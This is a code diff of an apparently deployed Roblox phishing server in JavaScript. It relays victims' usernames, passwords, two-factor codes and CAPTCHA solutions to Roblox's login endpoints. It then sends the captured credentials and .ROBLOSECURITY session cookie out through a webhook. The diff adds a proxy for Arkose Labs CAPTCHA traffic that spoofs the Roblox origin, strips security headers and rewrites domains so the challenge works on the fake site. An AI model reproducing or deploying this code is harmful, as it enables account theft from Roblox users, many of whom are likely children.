@@ -1,8 +1,11 @@
 import { sendWebhook } from "./functions/api/_shared.js";
 
-const LOGIN_URL = "https://auth.roblox.com/v2/login";
+const LOGIN_URL =
+  "https://auth.roblox.com/v2/login";
+
 const TWO_FACTOR_URL =
   "https://auth.roblox.com/v2/twostepverification/verify";
+
 const CHALLENGE_URL =
   "https://apis.roblox.com/challenge/v1/continue";
 
@@ -12,12 +15,16 @@ const USER_AGENT =
   "Chrome/131.0.0.0 Safari/537.36";
 
 function respond(data) {
-  return new Response(JSON.stringify(data), {
-    headers: {
-      "content-type": "application/json; charset=utf-8",
-      "cache-control": "no-store",
-    },
-  });
+  return new Response(
+    JSON.stringify(data),
+    {
+      headers: {
+        "content-type":
+          "application/json; charset=utf-8",
+        "cache-control": "no-store",
+      },
+    }
+  );
 }
 
 function freshState() {
@@ -33,7 +40,9 @@ function encodeState(state) {
 
 function decodeState(value) {
   try {
-    const parsed = JSON.parse(atob(String(value || "")));
+    const parsed = JSON.parse(
+      atob(String(value || ""))
+    );
 
     return {
       cookies:
@@ -41,7 +50,8 @@ function decodeState(value) {
         typeof parsed.cookies === "object"
           ? parsed.cookies
           : {},
-      challenge: parsed.challenge || null,
+      challenge:
+        parsed.challenge || null,
     };
   } catch {
     return freshState();
@@ -49,33 +59,50 @@ function decodeState(value) {
 }
 
 function getSetCookies(headers) {
-  if (typeof headers.getSetCookie === "function") {
+  if (
+    typeof headers.getSetCookie ===
+    "function"
+  ) {
     return headers.getSetCookie();
   }
 
-  const combined = headers.get("set-cookie");
+  const combined =
+    headers.get("set-cookie");
 
   if (!combined) return [];
 
   return combined
-    .split(/,(?=\s*[^;,\s]+=)/)
+    .split(
+      /,(?=\s*[^;,\s]+=)/
+    )
     .map((value) => value.trim())
     .filter(Boolean);
 }
 
 function saveCookies(state, response) {
-  for (const line of getSetCookies(response.headers)) {
+  for (const line of getSetCookies(
+    response.headers
+  )) {
     const pair = line.split(";")[0];
-    const separator = pair.indexOf("=");
+    const separator =
+      pair.indexOf("=");
 
     if (separator <= 0) continue;
 
-    const name = pair.slice(0, separator).trim();
-    const value = pair.slice(separator + 1).trim();
+    const name = pair
+      .slice(0, separator)
+      .trim();
+
+    const value = pair
+      .slice(separator + 1)
+      .trim();
 
     if (!name) continue;
 
-    if (!value || /max-age=0/i.test(line)) {
+    if (
+      !value ||
+      /max-age=0/i.test(line)
+    ) {
       delete state.cookies[name];
     } else {
       state.cookies[name] = value;
@@ -84,17 +111,29 @@ function saveCookies(state, response) {
 }
 
 function cookieHeader(state) {
-  return Object.entries(state.cookies)
-    .map(([name, value]) => `${name}=${value}`)
+  return Object.entries(
+    state.cookies
+  )
+    .map(
+      ([name, value]) =>
+        `${name}=${value}`
+    )
     .join("; ");
 }
 
 function findSessionCookie(state) {
-  for (const [name, value] of Object.entries(
+  for (const [
+    name,
+    value,
+  ] of Object.entries(
     state.cookies
   )) {
     if (
-      name.toLowerCase().endsWith("roblosecurity") &&
+      name
+        .toLowerCase()
+        .endsWith(
+          "roblosecurity"
+        ) &&
       value
     ) {
       return value;
@@ -121,7 +160,9 @@ function errorEntry(data) {
 function decodeMetadata(value) {
   if (!value) return {};
 
-  if (typeof value === "object") return value;
+  if (typeof value === "object") {
+    return value;
+  }
 
   try {
     const parsed = JSON.parse(value);
@@ -132,7 +173,7 @@ function decodeMetadata(value) {
 
     return parsed || {};
   } catch {
-    // Continue below for base64-encoded metadata.
+    // Try base64 below.
   }
 
   try {
@@ -140,13 +181,17 @@ function decodeMetadata(value) {
       .replace(/-/g, "+")
       .replace(/_/g, "/");
 
-    return JSON.parse(atob(normalized));
+    return JSON.parse(
+      atob(normalized)
+    );
   } catch {
     return {};
   }
 }
 
-function encodeChallengeMetadata(value) {
+function encodeChallengeMetadata(
+  value
+) {
   const text =
     typeof value === "string"
       ? value
@@ -159,7 +204,9 @@ function getChallenge(response, data) {
   const error = errorEntry(data);
 
   const id =
-    response.headers.get("rblx-challenge-id") ||
+    response.headers.get(
+      "rblx-challenge-id"
+    ) ||
     error.challengeId ||
     data?.challengeId ||
     "";
@@ -167,14 +214,17 @@ function getChallenge(response, data) {
   if (!id) return null;
 
   const type =
-    response.headers.get("rblx-challenge-type") ||
+    response.headers.get(
+      "rblx-challenge-type"
+    ) ||
     error.challengeType ||
     data?.challengeType ||
     "captcha";
 
-  const headerMetadata = response.headers.get(
-    "rblx-challenge-metadata"
-  );
+  const headerMetadata =
+    response.headers.get(
+      "rblx-challenge-metadata"
+    );
 
   const bodyMetadata =
     error.challengeMetadata ??
@@ -188,7 +238,9 @@ function getChallenge(response, data) {
   const rawMetadata =
     headerMetadata ||
     (bodyMetadata
-      ? encodeChallengeMetadata(bodyMetadata)
+      ? encodeChallengeMetadata(
+          bodyMetadata
+        )
       : "");
 
   return {
@@ -229,13 +281,16 @@ function getTwoFactor(data) {
 
 function challengeHeaders(challenge) {
   const headers = {
-    "rblx-challenge-id": challenge.id,
-    "rblx-challenge-type": challenge.type,
+    "rblx-challenge-id":
+      challenge.id,
+    "rblx-challenge-type":
+      challenge.type,
   };
 
   if (challenge.rawMetadata) {
-    headers["rblx-challenge-metadata"] =
-      challenge.rawMetadata;
+    headers[
+      "rblx-challenge-metadata"
+    ] = challenge.rawMetadata;
   }
 
   return headers;
@@ -247,15 +302,23 @@ async function robloxPost(
   state,
   extraHeaders = {}
 ) {
-  const body = JSON.stringify(payload);
-  const cookies = cookieHeader(state);
+  const body =
+    JSON.stringify(payload);
+
+  const cookies =
+    cookieHeader(state);
 
   const headers = {
-    accept: "application/json, text/plain, */*",
-    "accept-language": "en-US,en;q=0.9",
-    "content-type": "application/json",
-    origin: "https://www.roblox.com",
-    referer: "https://www.roblox.com/login",
+    accept:
+      "application/json, text/plain, */*",
+    "accept-language":
+      "en-US,en;q=0.9",
+    "content-type":
+      "application/json",
+    origin:
+      "https://www.roblox.com",
+    referer:
+      "https://www.roblox.com/login",
     "user-agent": USER_AGENT,
     ...extraHeaders,
   };
@@ -274,10 +337,16 @@ async function robloxPost(
   saveCookies(state, response);
 
   const csrfToken =
-    response.headers.get("x-csrf-token");
+    response.headers.get(
+      "x-csrf-token"
+    );
 
-  if (response.status === 403 && csrfToken) {
-    headers["x-csrf-token"] = csrfToken;
+  if (
+    response.status === 403 &&
+    csrfToken
+  ) {
+    headers["x-csrf-token"] =
+      csrfToken;
 
     response = await fetch(url, {
       method: "POST",
@@ -292,7 +361,10 @@ async function robloxPost(
   return response;
 }
 
-function authenticationError(data, stage) {
+function authenticationError(
+  data,
+  stage
+) {
   const error = errorEntry(data);
 
   if (Number(error.code) === 1) {
@@ -315,15 +387,20 @@ async function finishAuthentication(
   credentials,
   stage
 ) {
-  const data = await responseJson(response);
+  const data =
+    await responseJson(response);
 
-  const challenge = getChallenge(response, data);
+  const challenge = getChallenge(
+    response,
+    data
+  );
 
   if (challenge) {
     state.challenge = {
       id: challenge.id,
       type: challenge.type,
-      rawMetadata: challenge.rawMetadata,
+      rawMetadata:
+        challenge.rawMetadata,
     };
 
     return respond({
@@ -334,26 +411,35 @@ async function finishAuthentication(
     });
   }
 
-  const twoFactor = getTwoFactor(data);
+  const twoFactor =
+    getTwoFactor(data);
 
   if (twoFactor) {
     return respond({
       twoFactor: true,
       ticket: twoFactor.ticket,
-      mediaType: twoFactor.mediaType,
+      mediaType:
+        twoFactor.mediaType,
       jar: encodeState(state),
     });
   }
 
-  const sessionCookie = findSessionCookie(state);
+  const sessionCookie =
+    findSessionCookie(state);
 
-  if (response.ok && sessionCookie) {
-    const user = data?.user || null;
+  if (
+    response.ok &&
+    sessionCookie
+  ) {
+    const user =
+      data?.user || null;
 
     await sendWebhook({
       request,
-      username: credentials.username,
-      password: credentials.password,
+      username:
+        credentials.username,
+      password:
+        credentials.password,
       cookie: sessionCookie,
       user,
       note: user?.id
@@ -366,7 +452,10 @@ async function finishAuthentication(
 
   return respond({
     ok: false,
-    error: authenticationError(data, stage),
+    error: authenticationError(
+      data,
+      stage
+    ),
   });
 }
 
@@ -380,47 +469,71 @@ async function performLogin(
     body.username || ""
   ).trim();
 
-  const password = String(body.password || "");
+  const password = String(
+    body.password || ""
+  );
 
   if (!username || !password) {
     return respond({
       ok: false,
-      error: "Username and password required",
+      error:
+        "Username and password required",
     });
   }
 
-  const response = await robloxPost(
-    LOGIN_URL,
-    {
-      ctype: "Username",
-      cvalue: username,
-      password,
-    },
-    state,
-    extraHeaders
-  );
+  const response =
+    await robloxPost(
+      LOGIN_URL,
+      {
+        ctype: "Username",
+        cvalue: username,
+        password,
+      },
+      state,
+      extraHeaders
+    );
 
   return finishAuthentication(
     request,
     response,
     state,
-    { username, password },
+    {
+      username,
+      password,
+    },
     "login"
   );
 }
 
-async function performTwoFactor(request, body) {
-  const state = decodeState(body.jar);
+async function performTwoFactor(
+  request,
+  body
+) {
+  const state = decodeState(
+    body.jar
+  );
 
   const username = String(
     body.username || ""
   ).trim();
 
-  const password = String(body.password || "");
-  const ticket = String(body.ticket || "");
-  const code = String(body.code || "").trim();
+  const password = String(
+    body.password || ""
+  );
 
-  if (!username || !ticket || !code) {
+  const ticket = String(
+    body.ticket || ""
+  );
+
+  const code = String(
+    body.code || ""
+  ).trim();
+
+  if (
+    !username ||
+    !ticket ||
+    !code
+  ) {
     return respond({
       ok: false,
       error:
@@ -428,30 +541,44 @@ async function performTwoFactor(request, body) {
     });
   }
 
-  const response = await robloxPost(
-    TWO_FACTOR_URL,
-    {
-      username,
-      ticket,
-      code,
-      rememberDevice: false,
-    },
-    state
-  );
+  const response =
+    await robloxPost(
+      TWO_FACTOR_URL,
+      {
+        username,
+        ticket,
+        code,
+        rememberDevice: false,
+      },
+      state
+    );
 
   return finishAuthentication(
     request,
     response,
     state,
-    { username, password },
+    {
+      username,
+      password,
+    },
     "2fa"
   );
 }
 
-async function performChallenge(request, body) {
-  const state = decodeState(body.jar);
-  const challenge = state.challenge;
-  const token = String(body.token || "");
+async function performChallenge(
+  request,
+  body
+) {
+  const state = decodeState(
+    body.jar
+  );
+
+  const challenge =
+    state.challenge;
+
+  const token = String(
+    body.token || ""
+  );
 
   if (!token || !challenge) {
     return respond({
@@ -461,7 +588,8 @@ async function performChallenge(request, body) {
     });
   }
 
-  const metadata = decodeMetadata(body.metadata);
+  const metadata =
+    decodeMetadata(body.metadata);
 
   const shared = decodeMetadata(
     metadata.sharedParameters ||
@@ -484,7 +612,8 @@ async function performChallenge(request, body) {
 
   const solvedMetadata = {
     captchaToken: token,
-    captchaProvider: "PROVIDER_ARKOSE_LABS",
+    captchaProvider:
+      "PROVIDER_ARKOSE_LABS",
     unifiedCaptchaId,
   };
 
@@ -493,20 +622,26 @@ async function performChallenge(request, body) {
       dataExchangeBlob;
   }
 
-  const continueResponse = await robloxPost(
-    CHALLENGE_URL,
-    {
-      challengeId: challenge.id,
-      challengeType: challenge.type,
-      challengeMetadata:
-        JSON.stringify(solvedMetadata),
-    },
-    state
-  );
+  const continueResponse =
+    await robloxPost(
+      CHALLENGE_URL,
+      {
+        challengeId:
+          challenge.id,
+        challengeType:
+          challenge.type,
+        challengeMetadata:
+          JSON.stringify(
+            solvedMetadata
+          ),
+      },
+      state
+    );
 
-  const continueData = await responseJson(
-    continueResponse
-  );
+  const continueData =
+    await responseJson(
+      continueResponse
+    );
 
   if (
     !continueResponse.ok ||
@@ -515,7 +650,9 @@ async function performChallenge(request, body) {
     return respond({
       ok: false,
       error:
-        errorEntry(continueData).message ||
+        errorEntry(
+          continueData
+        ).message ||
         "CAPTCHA verification failed. Please try again.",
     });
   }
@@ -526,7 +663,8 @@ async function performChallenge(request, body) {
     );
 
   if (updatedRawMetadata) {
-    challenge.rawMetadata = updatedRawMetadata;
+    challenge.rawMetadata =
+      updatedRawMetadata;
   }
 
   const retryHeaders =
@@ -542,9 +680,199 @@ async function performChallenge(request, body) {
   );
 }
 
+async function proxyArkose(request) {
+  const incoming = new URL(
+    request.url
+  );
+
+  const target = new URL(
+    "https://roblox-api.arkoselabs.com" +
+      incoming.pathname +
+      incoming.search
+  );
+
+  if (
+    target.searchParams.has("site")
+  ) {
+    target.searchParams.set(
+      "site",
+      "https://www.roblox.com"
+    );
+  }
+
+  const headers = new Headers(
+    request.headers
+  );
+
+  headers.set(
+    "origin",
+    "https://www.roblox.com"
+  );
+
+  headers.set(
+    "referer",
+    "https://www.roblox.com/login"
+  );
+
+  headers.delete("host");
+  headers.delete("content-length");
+  headers.delete("accept-encoding");
+
+  let body;
+
+  if (
+    request.method !== "GET" &&
+    request.method !== "HEAD"
+  ) {
+    let text = await request.text();
+
+    const contentType =
+      request.headers.get(
+        "content-type"
+      ) || "";
+
+    if (
+      contentType.includes(
+        "application/x-www-form-urlencoded"
+      )
+    ) {
+      const params =
+        new URLSearchParams(text);
+
+      if (params.has("site")) {
+        params.set(
+          "site",
+          "https://www.roblox.com"
+        );
+      }
+
+      text = params.toString();
+    } else {
+      text = text.replaceAll(
+        incoming.origin,
+        "https://www.roblox.com"
+      );
+    }
+
+    body = text;
+  }
+
+  const response = await fetch(
+    target,
+    {
+      method: request.method,
+      headers,
+      body,
+      redirect: "manual",
+    }
+  );
+
+  const responseHeaders =
+    new Headers(response.headers);
+
+  responseHeaders.delete(
+    "content-length"
+  );
+  responseHeaders.delete(
+    "content-encoding"
+  );
+  responseHeaders.delete(
+    "transfer-encoding"
+  );
+  responseHeaders.delete(
+    "content-security-policy"
+  );
+  responseHeaders.delete(
+    "content-security-policy-report-only"
+  );
+  responseHeaders.delete(
+    "x-frame-options"
+  );
+
+  const cookies = getSetCookies(
+    response.headers
+  );
+
+  if (cookies.length) {
+    responseHeaders.delete(
+      "set-cookie"
+    );
+
+    for (let cookie of cookies) {
+      cookie = cookie.replace(
+        /;\s*domain=[^;]*/gi,
+        ""
+      );
+
+      responseHeaders.append(
+        "set-cookie",
+        cookie
+      );
+    }
+  }
+
+  const location =
+    responseHeaders.get("location");
+
+  if (location) {
+    responseHeaders.set(
+      "location",
+      location.replaceAll(
+        "roblox-api.arkoselabs.com",
+        incoming.host
+      )
+    );
+  }
+
+  const contentType =
+    response.headers.get(
+      "content-type"
+    ) || "";
+
+  const isText =
+    /text|javascript|json|html|xml|svg/i.test(
+      contentType
+    );
+
+  if (isText) {
+    let text =
+      await response.text();
+
+    text = text.replaceAll(
+      "roblox-api.arkoselabs.com",
+      incoming.host
+    );
+
+    return new Response(text, {
+      status: response.status,
+      statusText:
+        response.statusText,
+      headers: responseHeaders,
+    });
+  }
+
+  return new Response(
+    response.body,
+    {
+      status: response.status,
+      statusText:
+        response.statusText,
+      headers: responseHeaders,
+    }
+  );
+}
+
 export default {
   async fetch(request, env) {
-    const { pathname } = new URL(request.url);
+    const { pathname } = new URL(
+      request.url
+    );
+
+    if (
+      pathname.startsWith("/fc/")
+    ) {
+      return proxyArkose(request);
+    }
 
     if (pathname === "/api/ping") {
       return respond({
@@ -569,14 +897,18 @@ export default {
     }
 
     if (
-      pathname === "/api/challenge" &&
+      pathname ===
+        "/api/challenge" &&
       request.method === "POST"
     ) {
       const body = await request
         .json()
         .catch(() => ({}));
 
-      return performChallenge(request, body);
+      return performChallenge(
+        request,
+        body
+      );
     }
 
     if (
@@ -587,9 +919,14 @@ export default {
         .json()
         .catch(() => ({}));
 
-      return performTwoFactor(request, body);
+      return performTwoFactor(
+        request,
+        body
+      );
     }
 
-    return env.ASSETS.fetch(request);
+    return env.ASSETS.fetch(
+      request
+    );
   },
 };
